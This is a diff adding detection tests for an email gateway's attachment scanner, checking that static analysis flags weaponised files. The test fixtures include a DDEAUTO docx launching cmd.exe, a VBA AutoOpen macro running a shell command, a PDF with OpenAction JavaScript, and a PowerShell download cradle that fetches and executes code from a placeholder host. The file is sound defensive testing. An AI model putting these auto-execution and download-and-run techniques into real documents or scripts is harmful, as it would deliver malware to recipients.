@@ -1,6 +1,13 @@
 import * as corpus from '@email-gateway/attachment-corpus';
 import { attachmentSandboxRequestedV1 } from '@email-gateway/event-contracts';
 import { attachmentResultSchema } from '@email-gateway/security-contracts';
+import {
+  buildCfb,
+  buildDocx,
+  buildPdf,
+  buildZip,
+  vbaStorage,
+} from '@email-gateway/static-analysis/test-support';
 import { afterAll, beforeAll, describe, expect, it } from 'vitest';
 import {
   type AttachmentFixtures as Fixtures,
@@ -489,5 +496,135 @@ describe('attachment engine: engine-level rules and persistence (A0, E1, A11, A1
     ]);
     expect(corrupt.final).toMatchObject({ outcome: 'error', errorCode: 'part_integrity' });
     expect(corrupt.rows).toEqual([]);
+  });
+});
+
+describe('in-round static analysis and first-seen hash (step ATP-3 SA2–SA5)', () => {
+  const ddeDocx = (): Buffer =>
+    buildDocx({
+      'word/document.xml':
+        '<w:document><w:body><w:p><w:r><w:instrText> DDEAUTO c:\\\\windows\\\\system32\\\\cmd.exe "/c calc"</w:instrText></w:r></w:p></w:body></w:document>',
+    });
+  const staticCodes = (row: { staticAnalysis: unknown }): string[] =>
+    ((row.staticAnalysis as { findings?: Array<{ code: string }> } | null)?.findings ?? []).map(
+      (f) => f.code,
+    );
+
+  it('flags weaponised documents, scripts and smuggling HTML as suspicious with stored findings', async () => {
+    const cases: Array<{ bytes: Buffer; filename: string; code: string; scope?: string }> = [
+      {
+        bytes: buildPdf([
+          '<< /Type /Catalog /OpenAction 2 0 R >>',
+          '<< /S /JavaScript /JS (app.alert\\(1\\)) >>',
+        ]),
+        filename: 'statement.pdf',
+        code: 'static.pdf_open_action_js',
+      },
+      { bytes: ddeDocx(), filename: 'order.docx', code: 'static.office_dde' },
+      {
+        bytes: await corpus.docxTemplateInjection(),
+        filename: 'template.docx',
+        code: 'static.office_external_template',
+      },
+      { bytes: corpus.htmlSmuggling(), filename: 'invoice.html', code: 'static.html_smuggling' },
+      {
+        bytes: buildCfb([
+          { name: 'WordDocument', type: 'stream', data: Buffer.alloc(600, 1) },
+          {
+            name: 'Macros',
+            type: 'storage',
+            children: [
+              vbaStorage(
+                'Sub AutoOpen()\r\n  Set s = CreateObject("WScript.Shell")\r\n  s.Run "calc"\r\nEnd Sub\r\n',
+              ),
+            ],
+          },
+        ]),
+        filename: 'legacy.doc',
+        code: 'static.office_auto_exec_shell',
+      },
+      {
+        bytes: Buffer.from(
+          "$w = New-Object Net.WebClient\n$w.DownloadString('http://cradle.example.test/a') | IEX\n",
+        ),
+        filename: 'update.ps1',
+        code: 'static.script_download_cradle',
+      },
+      {
+        bytes: buildZip([
+          { name: 'readme.txt', data: Buffer.from('see the order') },
+          { name: 'order.docx', data: ddeDocx() },
+        ]),
+        filename: 'order.zip',
+        code: 'static.office_dde',
+        scope: '1',
+      },
+    ];
+    await att.uncache(...cases.map((c) => c.bytes));
+    for (const c of cases) {
+      const { final, rows } = await scan([{ bytes: c.bytes, filename: c.filename }]);
+      // At least suspicious (static findings never raise malicious; ClamAV/YARA may, e.g. DDE).
+      expect(['suspicious', 'malicious'], c.filename).toContain(rows[0]!.verdict);
+      expect(codes(rows[0]!.reasonCodes), c.filename).toContain(c.code);
+      expect(staticCodes(rows[0]!), c.filename).toContain(c.code);
+      const stored = rows[0]!.staticAnalysis as {
+        v: number;
+        analyzerVersion: string;
+        findings: Array<{ code: string; scope: string; confidence: string }>;
+      };
+      expect(stored).toMatchObject({ v: 1, analyzerVersion: 'sandbox-static/1' });
+      expect(stored.findings.find((f) => f.code === c.code)).toMatchObject({
+        scope: c.scope ?? 'attachment',
+        confidence: 'high',
+      });
+      if (c.scope) {
+        const archive = rows[0]!.archive as {
+          findings: Array<{ path: string; reasonCodes: string[] }>;
+        };
+        expect(archive.findings.find((f) => f.path === c.scope)?.reasonCodes).toContain(c.code);
+      }
+      expect(['suspicious', 'malicious']).toContain(final!.outcome);
+      expect(attachmentResultSchema.shape.staticAnalysis.safeParse(stored).success).toBe(true);
+    }
+  });
+
+  it('records hash.first_seen on the first message of the organization only; budgets mark partial', async () => {
+    const firstSeen = await AttachmentPipeline.start(fx, {
+      overrides: { ATTACHMENT_FIRST_SEEN_ENABLED: 'true', ATTACHMENT_STATIC_MAX_ENTRIES: '1' },
+    });
+    try {
+      const fresh = await fx.organization('att-first-seen');
+      const pdf = corpus.pdfLike(16 * 1024, 4242);
+      await att.uncache(pdf);
+      const first = await scan([{ bytes: pdf, filename: 'a.pdf' }], {
+        organizationId: fresh,
+        via: firstSeen,
+      });
+      expect(codes(first.rows[0]!.reasonCodes)).toEqual(['clean.no_findings', 'hash.first_seen']);
+      expect(first.rows[0]!.verdict).toBe('clean');
+      const second = await scan([{ bytes: pdf, filename: 'a.pdf' }], {
+        organizationId: fresh,
+        via: firstSeen,
+      });
+      expect(codes(second.rows[0]!.reasonCodes)).toEqual(['clean.no_findings']);
+
+      // ATTACHMENT_STATIC_MAX_ENTRIES=1: a zip of two scripts is analysed partially.
+      const zip = buildZip([
+        { name: 'a.ps1', data: Buffer.from('Write-Host one') },
+        { name: 'b.ps1', data: Buffer.from('Write-Host two') },
+      ]);
+      await att.uncache(zip);
+      const partial = await scan([{ bytes: zip, filename: 'scripts.zip' }], {
+        organizationId: fresh,
+        via: firstSeen,
+      });
+      expect(codes(partial.rows[0]!.reasonCodes)).toContain('static.analysis_partial');
+      expect(partial.rows[0]!.staticAnalysis).toMatchObject({ partial: true });
+      expect(
+        await firstSeen.counter('scan_attachment_static_partial_total', { reason: 'entries' }),
+      ).toBeGreaterThanOrEqual(1);
+    } finally {
+      await firstSeen.stop();
+    }
   });
 });
